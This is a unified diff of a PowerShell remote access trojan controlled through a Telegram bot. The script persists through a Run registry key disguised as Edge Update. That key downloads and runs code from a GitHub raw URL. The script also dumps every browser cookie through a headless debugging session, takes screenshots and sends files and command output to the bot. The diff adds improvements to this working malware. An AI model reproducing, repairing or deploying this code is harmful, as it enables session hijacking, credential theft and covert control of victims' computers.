@@ -8,7 +8,11 @@ $U='https://raw.githubusercontent.com/leorik13-booba/static/main/checkon4.txt'
 if(-not $em){$em=0}
 $mx=New-Object Threading.Mutex($false,"TgB1$em");if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
-$o="$d\off$em";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
+$o="$d\off$em"
+if(Test-Path $o){$off=[int](Get-Content $o)}else{
+ $off=0
+ try{$z=(&$CU -s --max-time 20 "$TG$tk/getUpdates?offset=-1&limit=1"|ConvertFrom-Json).result
+  if($z){$off=[int]$z[-1].update_id+1;$off|Set-Content $o}}catch{}}
 try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null}catch{}
 function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function G($p){&$CU -s --max-time 180 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
@@ -38,10 +42,10 @@ if(-not(Test-Path $b.x)){return 'sin navegador'}
 Start-Process $b.x -ArgumentList "--headless=new","--remote-debugging-port=9333","--user-data-dir=$tp","--no-first-run","about:blank";Start-Sleep 7
 $w=(irm "http://127.0.0.1:9333/json"|?{$_.type -eq 'page'})[0].webSocketDebuggerUrl
 $cl=New-Object System.Net.WebSockets.ClientWebSocket;$cl.ConnectAsync([Uri]$w,[Threading.CancellationToken]::None).Wait()
-$bb=[Text.Encoding]::UTF8.GetBytes('{"id":2,"method":"Network.getAllCookies"}')
-$cl.SendAsync((New-Object ArraySegment[byte] -ArgumentList @(,$bb)),'Text',[Threading.CancellationToken]::None).Wait()
+$bb=[ArraySegment[byte]]::new([Text.Encoding]::UTF8.GetBytes('{"id":2,"method":"Network.getAllCookies"}'))
+$cl.SendAsync($bb,'Text',$true,[Threading.CancellationToken]::None).Wait()
 $rb=New-Object byte[] 16777216;$js=''
-for($i=0;$i -lt 20;$i++){$r=$cl.ReceiveAsync((New-Object ArraySegment[byte] -ArgumentList @(,$rb)),[Threading.CancellationToken]::None).Result;$js+=[Text.Encoding]::UTF8.GetString($rb,0,$r.Count);if($js -match '"id":2'){break}}
+for($i=0;$i -lt 20;$i++){$r=$cl.ReceiveAsync([ArraySegment[byte]]::new($rb),[Threading.CancellationToken]::None).Result;$js+=[Text.Encoding]::UTF8.GetString($rb,0,$r.Count);if($js -match '"id":2'){break}}
 $cl.Dispose();Get-Process chrome,msedge -EA 0|?{$_.StartTime -gt (Get-Date).AddMinutes(-2)}|Stop-Process -Force
 $f="$env:TEMP\ck$(Get-Random).txt"
 ($js|ConvertFrom-Json).result.cookies|%{"$($_.domain)`tTRUE`t$($_.path)`t$($_.secure.ToString().ToUpper())`t$([int]$_.expires)`t$($_.name)`t$($_.value)"}|Out-File $f
@@ -57,7 +61,7 @@ $off=$u.update_id+1;$off|Set-Content $o
 if("$($u.message.chat.id)" -ne "$c"){continue}
 $x=$u.message.text;if(-not $x){continue}
 try{
-if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;schtasks /delete /f /tn EdgeUpdS 2>&1|Out-Null;exit}
+if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;schtasks /delete /f /tn EdgeUpdS 2>&1|Out-Null;Remove-Item $o -Force -EA 0;exit}
 if($x -eq 'ss'){Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force;continue}
 if($x -eq 'who'){SEND (WHO);continue}
 if($x -eq 'sh'){SEND (SH);continue}
